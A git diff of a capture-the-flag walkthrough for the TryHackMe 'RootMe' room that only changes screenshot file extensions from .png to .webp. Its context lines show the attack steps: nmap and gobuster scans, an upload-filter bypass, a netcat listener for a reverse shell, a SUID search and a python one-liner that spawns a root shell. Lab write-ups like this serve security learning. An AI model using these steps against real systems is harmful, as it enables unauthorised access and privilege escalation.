@@ -25,7 +25,7 @@ nmap 10.48.168.116
 sudo nmap -sCV -p 22,80 10.48.168.116
 ```
 
-![Nmap Output](./img/thm-rootme/Nmap-output.png)
+![Nmap Output](./img/thm-rootme/Nmap-output.webp)
 
 From the scan result, I noticed that:
 
@@ -34,7 +34,7 @@ From the scan result, I noticed that:
 
 As usual, I browsed the site first.
 
-![RootMe: Website](./img/thm-rootme/web.png)
+![RootMe: Website](./img/thm-rootme/web.webp)
 
 There was nothing interesting on the main page, and I didn’t find anything useful in the page source either.
 
@@ -48,11 +48,11 @@ I used [**Gobuster**](https://www.kali.org/tools/gobuster/) to enumerate the sit
 gobuster dir -u http://10.48.168.116/ -w /usr/share/wordlists/dirb/common.txt
 ```
 
-![Gobuster Output](./img/thm-rootme/gobuster-output.png)
+![Gobuster Output](./img/thm-rootme/gobuster-output.webp)
 
 Then I accessed `/panel` directory.
 
-![RootMe: Website /panel](./img/thm-rootme/web-panel.png)
+![RootMe: Website /panel](./img/thm-rootme/web-panel.webp)
 
 Here, I can upload a file.
 
@@ -81,7 +81,7 @@ nc -lvp 4418
 
 And I uploaded the file.
 
-![RootMe: Website /panel Error](./img/thm-rootme/web-panel-err.png)
+![RootMe: Website /panel Error](./img/thm-rootme/web-panel-err.webp)
 
 However, the server rejected it because `.php` file extension was not allowed.
 
@@ -95,7 +95,7 @@ And the upload was successful.
 
 After that, I navigated to `/uploads` directory and clicked the uploaded file.
 
-![RootMe: Website /uploads](./img/thm-rootme/web-uploads.png)
+![RootMe: Website /uploads](./img/thm-rootme/web-uploads.webp)
 
 Once triggered, I received a reverse shell connection.
 
@@ -111,7 +111,7 @@ ls
 cat user.txt
 ```
 
-![User Flag](./img/thm-rootme/user-flag.png)
+![User Flag](./img/thm-rootme/user-flag.webp)
 
 ---
 
@@ -123,7 +123,7 @@ I searched for SUID binaries:
 find / -perm -4000 -type f 2>/dev/null
 ```
 
-![SUID Results](./img/thm-rootme/SUIDs.png)
+![SUID Results](./img/thm-rootme/SUIDs.webp)
 
 I noticed `python2.7` with the SUID bit set.
 
@@ -133,7 +133,7 @@ I looked it up on [GTFOBins](https://gtfobins.org/gtfobins/python/) and used the
 python -c 'import os; os.execl("/bin/sh", "sh", "-p")'
 ```
 
-![PrivEsc](./img/thm-rootme/privesc.png)
+![PrivEsc](./img/thm-rootme/privesc.webp)
 
 Because the binary was running with SUID privileges, this spawned a root shell.
 
@@ -145,7 +145,7 @@ ls
 cat root.txt
 ```
 
-![Root Flag](./img/thm-rootme/root-flag.png)
+![Root Flag](./img/thm-rootme/root-flag.webp)
 
 Bomba! Settleee.
 
